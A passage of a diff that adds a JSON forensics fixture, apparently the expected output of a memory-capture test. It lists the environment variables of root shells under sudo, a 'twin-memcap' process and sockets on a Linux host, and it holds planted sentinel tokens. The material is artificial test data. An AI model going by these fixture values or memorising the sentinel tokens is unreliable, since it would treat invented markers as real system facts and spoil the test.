+      "comm": "sh",
+      "args": "SUDO_HOME /home/twin"
+    },
+    {
+      "pid": 22271,
+      "comm": "sh",
+      "args": "TWIN_SENTINEL_ENV TWIN_SENTINEL_ENV_d55be851c2419663b9c3f00dd1e37da8"
+    },
+    {
+      "pid": 22271,
+      "comm": "sh",
+      "args": "SUDO_UID 1000"
+    },
+    {
+      "pid": 22271,
+      "comm": "sh",
+      "args": "TWIN_SENTINEL_FIXTURE sentinel-1013-e7d0a5d1"
+    },
+    {
+      "pid": 22271,
+      "comm": "sh",
+      "args": "LOGNAME root"
+    },
+    {
+      "pid": 22271,
+      "comm": "sh",
+      "args": "TERM unknown"
+    },
+    {
+      "pid": 22271,
+      "comm": "sh",
+      "args": "PATH /usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+    },
+    {
+      "pid": 22271,
+      "comm": "sh",
+      "args": "LANG C.UTF-8"
+    },
+    {
+      "pid": 22271,
+      "comm": "sh",
+      "args": "SUDO_COMMAND /usr/bin/sh -s"
+    },
+    {
+      "pid": 22271,
+      "comm": "sh",
+      "args": "SHELL /bin/bash"
+    },
+    {
+      "pid": 22271,
+      "comm": "sh",
+      "args": "SUDO_USER twin"
+    },
+    {
+      "pid": 22271,
+      "comm": "sh",
+      "args": "PWD /home/twin"
+    },
+    {
+      "pid": 22272,
+      "comm": "sleep",
+      "args": "SUDO_GID 1000"
+    },
+    {
+      "pid": 22272,
+      "comm": "sleep",
+      "args": "MAIL /var/mail/root"
+    },
+    {
+      "pid": 22272,
+      "comm": "sleep",
+      "args": "USER root"
+    },
+    {
+      "pid": 22272,
+      "comm": "sleep",
+      "args": "HOME /root"
+    },
+    {
+      "pid": 22272,
+      "comm": "sleep",
+      "args": "SUDO_HOME /home/twin"
+    },
+    {
+      "pid": 22272,
+      "comm": "sleep",
+      "args": "TWIN_SENTINEL_ENV TWIN_SENTINEL_ENV_d55be851c2419663b9c3f00dd1e37da8"
+    },
+    {
+      "pid": 22272,
+      "comm": "sleep",
+      "args": "SUDO_UID 1000"
+    },
+    {
+      "pid": 22272,
+      "comm": "sleep",
+      "args": "TWIN_SENTINEL_FIXTURE sentinel-1013-e7d0a5d1"
+    },
+    {
+      "pid": 22272,
+      "comm": "sleep",
+      "args": "LOGNAME root"
+    },
+    {
+      "pid": 22272,
+      "comm": "sleep",
+      "args": "TERM unknown"
+    },
+    {
+      "pid": 22272,
+      "comm": "sleep",
+      "args": "PATH /usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+    },
+    {
+      "pid": 22272,
+      "comm": "sleep",
+      "args": "LANG C.UTF-8"
+    },
+    {
+      "pid": 22272,
+      "comm": "sleep",
+      "args": "SUDO_COMMAND /usr/bin/sh -s"
+    },
+    {
+      "pid": 22272,
+      "comm": "sleep",
+      "args": "SHELL /bin/bash"
+    },
+    {
+      "pid": 22272,
+      "comm": "sleep",
+      "args": "SUDO_USER twin"
+    },
+    {
+      "pid": 22272,
+      "comm": "sleep",
+      "args": "PWD /home/twin"
+    },
+    {
+      "pid": 22273,
+      "comm": "sleep",
+      "args": "SUDO_GID 1000"
+    },
+    {
+      "pid": 22273,
+      "comm": "sleep",
+      "args": "MAIL /var/mail/root"
+    },
+    {
+      "pid": 22273,
+      "comm": "sleep",
+      "args": "USER root"
+    },
+    {
+      "pid": 22273,
+      "comm": "sleep",
+      "args": "HOME /root"
+    },
+    {
+      "pid": 22273,
+      "comm": "sleep",
+      "args": "SUDO_HOME /home/twin"
+    },
+    {
+      "pid": 22273,
+      "comm": "sleep",
+      "args": "SUDO_UID 1000"
+    },
+    {
+      "pid": 22273,
+      "comm": "sleep",
+      "args": "LOGNAME root"
+    },
+    {
+      "pid": 22273,
+      "comm": "sleep",
+      "args": "TERM unknown"
+    },
+    {
+      "pid": 22273,
+      "comm": "sleep",
+      "args": "PATH /usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+    },
+    {
+      "pid": 22273,
+      "comm": "sleep",
+      "args": "LANG C.UTF-8"
+    },
+    {
+      "pid": 22273,
+      "comm": "sleep",
+      "args": "SUDO_COMMAND /usr/bin/sh -s"
+    },
+    {
+      "pid": 22273,
+      "comm": "sleep",
+      "args": "SHELL /bin/bash"
+    },
+    {
+      "pid": 22273,
+      "comm": "sleep",
+      "args": "SUDO_USER twin"
+    },
+    {
+      "pid": 22273,
+      "comm": "sleep",
+      "args": "PWD /home/twin"
+    },
+    {
+      "pid": 22288,
+      "comm": "TWINSENT_4d755d",
+      "args": "SUDO_GID 1000"
+    },
+    {
+      "pid": 22288,
+      "comm": "TWINSENT_4d755d",
+      "args": "MAIL /var/mail/root"
+    },
+    {
+      "pid": 22288,
+      "comm": "TWINSENT_4d755d",
+      "args": "USER root"
+    },
+    {
+      "pid": 22288,
+      "comm": "TWINSENT_4d755d",
+      "args": "HOME /root"
+    },
+    {
+      "pid": 22288,
+      "comm": "TWINSENT_4d755d",
+      "args": "SUDO_HOME /home/twin"
+    },
+    {
+      "pid": 22288,
+      "comm": "TWINSENT_4d755d",
+      "args": "SUDO_UID 1000"
+    },
+    {
+      "pid": 22288,
+      "comm": "TWINSENT_4d755d",
+      "args": "LOGNAME root"
+    },
+    {
+      "pid": 22288,
+      "comm": "TWINSENT_4d755d",
+      "args": "TERM unknown"
+    },
+    {
+      "pid": 22288,
+      "comm": "TWINSENT_4d755d",
+      "args": "PATH /usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+    },
+    {
+      "pid": 22288,
+      "comm": "TWINSENT_4d755d",
+      "args": "LANG C.UTF-8"
+    },
+    {
+      "pid": 22288,
+      "comm": "TWINSENT_4d755d",
+      "args": "SUDO_COMMAND /usr/bin/sh -s"
+    },
+    {
+      "pid": 22288,
+      "comm": "TWINSENT_4d755d",
+      "args": "SHELL /bin/bash"
+    },
+    {
+      "pid": 22288,
+      "comm": "TWINSENT_4d755d",
+      "args": "SUDO_USER twin"
+    },
+    {
+      "pid": 22288,
+      "comm": "TWINSENT_4d755d",
+      "args": "PWD /home/twin"
+    },
+    {
+      "pid": 24118,
+      "comm": "sudo",
+      "args": "SHELL /bin/bash"
+    },
+    {
+      "pid": 24118,
+      "comm": "sudo",
+      "args": "PWD /home/twin"
+    },
+    {
+      "pid": 24118,
+      "comm": "sudo",
+      "args": "LOGNAME twin"
+    },
+    {
+      "pid": 24118,
+      "comm": "sudo",
+      "args": "XDG_SESSION_TYPE tty"
+    },
+    {
+      "pid": 24118,
+      "comm": "sudo",
+      "args": "MOTD_SHOWN pam"
+    },
+    {
+      "pid": 24118,
+      "comm": "sudo",
+      "args": "HOME /home/twin"
+    },
+    {
+      "pid": 24118,
+      "comm": "sudo",
+      "args": "LANG C.UTF-8"
+    },
+    {
+      "pid": 24118,
+      "comm": "sudo",
+      "args": "SSH_CONNECTION 10.255.255.249 55194 10.64.0.4 22"
+    },
+    {
+      "pid": 24118,
+      "comm": "sudo",
+      "args": "XDG_SESSION_CLASS user"
+    },
+    {
+      "pid": 24118,
+      "comm": "sudo",
+      "args": "USER twin"
+    },
+    {
+      "pid": 24118,
+      "comm": "sudo",
+      "args": "SHLVL 0"
+    },
+    {
+      "pid": 24118,
+      "comm": "sudo",
+      "args": "XDG_SESSION_ID 493"
+    },
+    {
+      "pid": 24118,
+      "comm": "sudo",
+      "args": "XDG_RUNTIME_DIR /run/user/1000"
+    },
+    {
+      "pid": 24118,
+      "comm": "sudo",
+      "args": "SSH_CLIENT 10.255.255.249 55194 22"
+    },
+    {
+      "pid": 24118,
+      "comm": "sudo",
+      "args": "PATH /usr/local/bin:/usr/bin:/bin:/usr/games"
+    },
+    {
+      "pid": 24118,
+      "comm": "sudo",
+      "args": "_ /usr/bin/sudo"
+    },
+    {
+      "pid": 24120,
+      "comm": "bash",
+      "args": "LANG C.UTF-8"
+    },
+    {
+      "pid": 24120,
+      "comm": "bash",
+      "args": "PATH /usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+    },
+    {
+      "pid": 24120,
+      "comm": "bash",
+      "args": "MAIL /var/mail/root"
+    },
+    {
+      "pid": 24120,
+      "comm": "bash",
+      "args": "LOGNAME root"
+    },
+    {
+      "pid": 24120,
+      "comm": "bash",
+      "args": "USER root"
+    },
+    {
+      "pid": 24120,
+      "comm": "bash",
+      "args": "HOME /root"
+    },
+    {
+      "pid": 24120,
+      "comm": "bash",
+      "args": "SHELL /bin/bash"
+    },
+    {
+      "pid": 24120,
+      "comm": "bash",
+      "args": "TERM unknown"
+    },
+    {
+      "pid": 24120,
+      "comm": "bash",
+      "args": "SUDO_COMMAND /usr/bin/bash -s"
+    },
+    {
+      "pid": 24120,
+      "comm": "bash",
+      "args": "SUDO_USER twin"
+    },
+    {
+      "pid": 24120,
+      "comm": "bash",
+      "args": "SUDO_UID 1000"
+    },
+    {
+      "pid": 24120,
+      "comm": "bash",
+      "args": "SUDO_GID 1000"
+    },
+    {
+      "pid": 24120,
+      "comm": "bash",
+      "args": "SUDO_HOME /home/twin"
+    },
+    {
+      "pid": 24121,
+      "comm": "twin-memcap",
+      "args": "SHELL /bin/bash"
+    },
+    {
+      "pid": 24121,
+      "comm": "twin-memcap",
+      "args": "SUDO_GID 1000"
+    },
+    {
+      "pid": 24121,
+      "comm": "twin-memcap",
+      "args": "SUDO_COMMAND /usr/bin/bash -s"
+    },
+    {
+      "pid": 24121,
+      "comm": "twin-memcap",
+      "args": "SUDO_USER twin"
+    },
+    {
+      "pid": 24121,
+      "comm": "twin-memcap",
+      "args": "PWD /home/twin"
+    },
+    {
+      "pid": 24121,
+      "comm": "twin-memcap",
+      "args": "LOGNAME root"
+    },
+    {
+      "pid": 24121,
+      "comm": "twin-memcap",
+      "args": "SUDO_HOME /home/twin"
+    },
+    {
+      "pid": 24121,
+      "comm": "twin-memcap",
+      "args": "HOME /root"
+    },
+    {
+      "pid": 24121,
+      "comm": "twin-memcap",
+      "args": "LANG C.UTF-8"
+    },
+    {
+      "pid": 24121,
+      "comm": "twin-memcap",
+      "args": "TERM unknown"
+    },
+    {
+      "pid": 24121,
+      "comm": "twin-memcap",
+      "args": "USER root"
+    },
+    {
+      "pid": 24121,
+      "comm": "twin-memcap",
+      "args": "SHLVL 1"
+    },
+    {
+      "pid": 24121,
+      "comm": "twin-memcap",
+      "args": "PATH /usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+    },
+    {
+      "pid": 24121,
+      "comm": "twin-memcap",
+      "args": "SUDO_UID 1000"
+    },
+    {
+      "pid": 24121,
+      "comm": "twin-memcap",
+      "args": "MAIL /var/mail/root"
+    },
+    {
+      "pid": 24121,
+      "comm": "twin-memcap",
+      "args": "_ /tmp/twin-memcap"
+    }
+  ],
+  "sockstat": [
+    {
+      "pid": 1,
+      "comm": "systemd",
+      "local": "groups:0x00000002:1",
+      "remote": "group:0x00000000:0",
+      "state": "UNCONNECTED",
+      "proto": "NETLINK_KOBJECT_UEVENT",
+      "family": "AF_NETLINK"
+    },
+    {
+      "pid": 1,
+      "comm": "systemd",
+      "local": "-:1543",
+      "remote": "-:1544",
+      "state": "CONNECTED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 1,
+      "comm": "systemd",
+      "local": "-:1544",
+      "remote": "-:1543",
+      "state": "CONNECTED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 1,
+      "comm": "systemd",
+      "local": "/run/systemd/private:1545",
+      "remote": "-:-",
+      "state": "LISTEN",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 1,
+      "comm": "systemd",
+      "local": "/run/systemd/userdb/io.systemd.DynamicUser:1546",
+      "remote": "-:-",
+      "state": "LISTEN",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 1,
+      "comm": "systemd",
+      "local": "/run/systemd/io.systemd.ManagedOOM:1547",
+      "remote": "-:-",
+      "state": "LISTEN",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 1,
+      "comm": "systemd",
+      "local": "-:1",
+      "remote": "group:0x00000000,lkm:nfnetlink:0",
+      "state": "UNCONNECTED",
+      "proto": "NETLINK_NETFILTER",
+      "family": "AF_NETLINK"
+    },
+    {
+      "pid": 1,
+      "comm": "systemd",
+      "local": "-:2076",
+      "remote": "/run/systemd/journal/socket:1565",
+      "state": "UNCONNECTED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 1,
+      "comm": "systemd",
+      "local": "-:1",
+      "remote": "group:0x00000000:0",
+      "state": "UNCONNECTED",
+      "proto": "NETLINK_AUDIT",
+      "family": "AF_NETLINK"
+    },
+    {
+      "pid": 1,
+      "comm": "systemd",
+      "local": "/run/systemd/notify:1538",
+      "remote": "-:-",
+      "state": "UNCONNECTED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 1,
+      "comm": "systemd",
+      "local": "-:1539",
+      "remote": "-:1540",
+      "state": "CONNECTED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 1,
+      "comm": "systemd",
+      "local": "-:1540",
+      "remote": "-:1539",
+      "state": "CONNECTED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 1,
+      "comm": "systemd",
+      "local": "-:1541",
+      "remote": "-:1542",
+      "state": "CONNECTED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 1,
+      "comm": "systemd",
+      "local": "-:1542",
+      "remote": "-:1541",
+      "state": "CONNECTED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 1,
+      "comm": "systemd",
+      "local": "groups:0x00000001:3178783742",
+      "remote": "group:0x00000000:0",
+      "state": "UNCONNECTED",
+      "proto": "NETLINK_KOBJECT_UEVENT",
+      "family": "AF_NETLINK"
+    },
+    {
+      "pid": 1,
+      "comm": "systemd",
+      "local": "/run/uuidd/request:6198",
+      "remote": "-:-",
+      "state": "LISTEN",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 1,
+      "comm": "systemd",
+      "local": "/run/systemd/journal/dev-log:1564",
+      "remote": "-:-",
+      "state": "UNCONNECTED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 1,
+      "comm": "systemd",
+      "local": "/run/systemd/journal/socket:1565",
+      "remote": "-:-",
+      "state": "UNCONNECTED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 1,
+      "comm": "systemd",
+      "local": "/run/systemd/journal/stdout:1566",
+      "remote": "-:-",
+      "state": "LISTEN",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 1,
+      "comm": "systemd",
+      "local": "/run/dbus/system_bus_socket:6194",
+      "remote": "-:-",
+      "state": "LISTEN",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 1,
+      "comm": "systemd",
+      "local": ":6320",
+      "remote": "/run/dbus/system_bus_socket:6321",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 1,
+      "comm": "systemd",
+      "local": "groups:0x800405dd:1",
+      "remote": "group:0x00000000:0",
+      "state": "UNCONNECTED",
+      "proto": "NETLINK_ROUTE",
+      "family": "AF_NETLINK"
+    },
+    {
+      "pid": 1,
+      "comm": "systemd",
+      "local": "/run/systemd/io.systemd.sysext:2530",
+      "remote": "-:-",
+      "state": "LISTEN",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 1,
+      "comm": "systemd",
+      "local": "-:-",
+      "remote": "-:-",
+      "state": "UNCONNECTED",
+      "proto": "-",
+      "family": "AF_VSOCK"
+    },
+    {
+      "pid": 1,
+      "comm": "systemd",
+      "local": "/run/systemd/io.systemd.Credentials:1563",
+      "remote": "-:-",
+      "state": "LISTEN",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 1,
+      "comm": "systemd",
+      "local": "/run/systemd/journal/stdout:2395",
+      "remote": "-:2391",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 1,
+      "comm": "systemd",
+      "local": "/run/systemd/journal/stdout:1987",
+      "remote": "-:1986",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 1,
+      "comm": "systemd",
+      "local": "/run/systemd/journal/stdout:2346",
+      "remote": "-:2338",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 1,
+      "comm": "systemd",
+      "local": "/run/systemd/journal/stdout:5216",
+      "remote": "-:5215",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 1,
+      "comm": "systemd",
+      "local": "/run/systemd/journal/stdout:5437",
+      "remote": "-:6226",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 1,
+      "comm": "systemd",
+      "local": "/run/systemd/journal/stdout:5498",
+      "remote": "-:6280",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 1,
+      "comm": "systemd",
+      "local": "/run/systemd/journal/stdout:5677",
+      "remote": "-:5676",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 1,
+      "comm": "systemd",
+      "local": "/run/systemd/journal/stdout:5684",
+      "remote": "-:6467",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 1,
+      "comm": "systemd",
+      "local": "/run/systemd/journal/stdout:5827",
+      "remote": "-:6660",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 1,
+      "comm": "systemd",
+      "local": "/run/systemd/journal/stdout:20570",
+      "remote": "-:20568",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 1,
+      "comm": "systemd",
+      "local": "/run/systemd/journal/stdout:25750",
+      "remote": "-:25365",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 1,
+      "comm": "systemd",
+      "local": "/run/ssh-unix-local/socket:6195",
+      "remote": "-:-",
+      "state": "LISTEN",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 1,
+      "comm": "systemd",
+      "local": "/run/systemd/io.systemd.Hostname:6197",
+      "remote": "-:-",
+      "state": "LISTEN",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 1,
+      "comm": "systemd",
+      "local": "/run/udev/control:1568",
+      "remote": "-:-",
+      "state": "UNCONNECTED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 304,
+      "comm": "systemd-journal",
+      "local": "/run/systemd/journal/dev-log:1564",
+      "remote": "-:-",
+      "state": "UNCONNECTED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 304,
+      "comm": "systemd-journal",
+      "local": "/run/systemd/journal/socket:1565",
+      "remote": "-:-",
+      "state": "UNCONNECTED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 304,
+      "comm": "systemd-journal",
+      "local": "/run/systemd/journal/stdout:1566",
+      "remote": "-:-",
+      "state": "LISTEN",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 304,
+      "comm": "systemd-journal",
+      "local": "/run/systemd/journal/io.systemd.journal:1724",
+      "remote": "-:-",
+      "state": "LISTEN",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 304,
+      "comm": "systemd-journal",
+      "local": "-:1727",
+      "remote": "/run/systemd/notify:1538",
+      "state": "UNCONNECTED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 304,
+      "comm": "systemd-journal",
+      "local": "/run/systemd/journal/stdout:2346",
+      "remote": "-:2338",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 304,
+      "comm": "systemd-journal",
+      "local": "/run/systemd/journal/stdout:5827",
+      "remote": "-:6660",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 304,
+      "comm": "systemd-journal",
+      "local": "/run/systemd/journal/stdout:2395",
+      "remote": "-:2391",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 304,
+      "comm": "systemd-journal",
+      "local": "/run/systemd/journal/stdout:1987",
+      "remote": "-:1986",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 304,
+      "comm": "systemd-journal",
+      "local": "/run/systemd/journal/stdout:5216",
+      "remote": "-:5215",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 304,
+      "comm": "systemd-journal",
+      "local": "/run/systemd/journal/stdout:5437",
+      "remote": "-:6226",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 304,
+      "comm": "systemd-journal",
+      "local": "/run/systemd/journal/stdout:5677",
+      "remote": "-:5676",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 304,
+      "comm": "systemd-journal",
+      "local": "/run/systemd/journal/stdout:5498",
+      "remote": "-:6280",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 304,
+      "comm": "systemd-journal",
+      "local": "/run/systemd/journal/stdout:5684",
+      "remote": "-:6467",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 304,
+      "comm": "systemd-journal",
+      "local": "/run/systemd/journal/stdout:20570",
+      "remote": "-:20568",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 304,
+      "comm": "systemd-journal",
+      "local": "/run/systemd/journal/stdout:25750",
+      "remote": "-:25365",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 356,
+      "comm": "systemd-resolve",
+      "local": "-:1986",
+      "remote": "/run/systemd/journal/stdout:1987",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 356,
+      "comm": "systemd-resolve",
+      "local": "-:1986",
+      "remote": "/run/systemd/journal/stdout:1987",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 356,
+      "comm": "systemd-resolve",
+      "local": "-:2383",
+      "remote": "/run/systemd/journal/socket:1565",
+      "state": "UNCONNECTED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 356,
+      "comm": "systemd-resolve",
+      "local": "groups:0x00000111:356",
+      "remote": "group:0x00000000:0",
+      "state": "UNCONNECTED",
+      "proto": "NETLINK_ROUTE",
+      "family": "AF_NETLINK"
+    },
+    {
+      "pid": 356,
+      "comm": "systemd-resolve",
+      "local": "0.0.0.0:5355",
+      "remote": "0.0.0.0:0",
+      "state": "UNCONNECTED",
+      "proto": "UDP",
+      "family": "AF_INET"
+    },
+    {
+      "pid": 356,
+      "comm": "systemd-resolve",
+      "local": "0.0.0.0:5355",
+      "remote": "0.0.0.0:0",
+      "state": "LISTEN",
+      "proto": "TCP",
+      "family": "AF_INET"
+    },
+    {
+      "pid": 356,
+      "comm": "systemd-resolve",
+      "local": ":::5355",
+      "remote": ":::0",
+      "state": "UNCONNECTED",
+      "proto": "UDP",
+      "family": "AF_INET6"
+    },
+    {
+      "pid": 356,
+      "comm": "systemd-resolve",
+      "local": ":::5355",
+      "remote": ":::0",
+      "state": "LISTEN",
+      "proto": "TCP",
+      "family": "AF_INET6"
+    },
+    {
+      "pid": 356,
+      "comm": "systemd-resolve",
+      "local": "127.0.0.53:53",
+      "remote": "0.0.0.0:0",
+      "state": "UNCONNECTED",
+      "proto": "UDP",
+      "family": "AF_INET"
+    },
+    {
+      "pid": 356,
+      "comm": "systemd-resolve",
+      "local": "127.0.0.53:53",
+      "remote": "0.0.0.0:0",
+      "state": "LISTEN",
+      "proto": "TCP",
+      "family": "AF_INET"
+    },
+    {
+      "pid": 356,
+      "comm": "systemd-resolve",
+      "local": "127.0.0.54:53",
+      "remote": "0.0.0.0:0",
+      "state": "UNCONNECTED",
+      "proto": "UDP",
+      "family": "AF_INET"
+    },
+    {
+      "pid": 356,
+      "comm": "systemd-resolve",
+      "local": "127.0.0.54:53",
+      "remote": "0.0.0.0:0",
+      "state": "LISTEN",
+      "proto": "TCP",
+      "family": "AF_INET"
+    },
+    {
+      "pid": 356,
+      "comm": "systemd-resolve",
+      "local": "/run/systemd/resolve/io.systemd.Resolve:2511",
+      "remote": "-:-",
+      "state": "LISTEN",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 356,
+      "comm": "systemd-resolve",
+      "local": "/run/systemd/resolve/io.systemd.Resolve.Monitor:2512",
+      "remote": "-:-",
+      "state": "LISTEN",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 356,
+      "comm": "systemd-resolve",
+      "local": ":5415",
+      "remote": "/run/dbus/system_bus_socket:6246",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 357,
+      "comm": "systemd-timesyn",
+      "local": "-:2338",
+      "remote": "/run/systemd/journal/stdout:2346",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 357,
+      "comm": "systemd-timesyn",
+      "local": "-:2338",
+      "remote": "/run/systemd/journal/stdout:2346",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 357,
+      "comm": "systemd-timesyn",
+      "local": "-:2027",
+      "remote": "/run/systemd/journal/socket:1565",
+      "state": "UNCONNECTED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 357,
+      "comm": "systemd-timesyn",
+      "local": "-:2033",
+      "remote": "-:2034",
+      "state": "CONNECTED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 357,
+      "comm": "systemd-timesyn",
+      "local": "-:2034",
+      "remote": "-:2033",
+      "state": "CONNECTED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 357,
+      "comm": "systemd-timesyn",
+      "local": "-:2035",
+      "remote": "-:2036",
+      "state": "CONNECTED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 357,
+      "comm": "systemd-timesyn",
+      "local": "-:2036",
+      "remote": "-:2035",
+      "state": "CONNECTED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 357,
+      "comm": "systemd-timesyn",
+      "local": ":5412",
+      "remote": "/run/dbus/system_bus_socket:6244",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 357,
+      "comm": "sd-resolve",
+      "local": "-:2338",
+      "remote": "/run/systemd/journal/stdout:2346",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 357,
+      "comm": "sd-resolve",
+      "local": "-:2338",
+      "remote": "/run/systemd/journal/stdout:2346",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 357,
+      "comm": "sd-resolve",
+      "local": "-:2027",
+      "remote": "/run/systemd/journal/socket:1565",
+      "state": "UNCONNECTED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 357,
+      "comm": "sd-resolve",
+      "local": "-:2033",
+      "remote": "-:2034",
+      "state": "CONNECTED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 357,
+      "comm": "sd-resolve",
+      "local": "-:2034",
+      "remote": "-:2033",
+      "state": "CONNECTED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 357,
+      "comm": "sd-resolve",
+      "local": "-:2035",
+      "remote": "-:2036",
+      "state": "CONNECTED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 357,
+      "comm": "sd-resolve",
+      "local": "-:2036",
+      "remote": "-:2035",
+      "state": "CONNECTED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 357,
+      "comm": "sd-resolve",
+      "local": ":5412",
+      "remote": "/run/dbus/system_bus_socket:6244",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 370,
+      "comm": "systemd-udevd",
+      "local": "-:2391",
+      "remote": "/run/systemd/journal/stdout:2395",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 370,
+      "comm": "systemd-udevd",
+      "local": "-:2391",
+      "remote": "/run/systemd/journal/stdout:2395",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 370,
+      "comm": "systemd-udevd",
+      "local": "groups:0x00000001:3178783742",
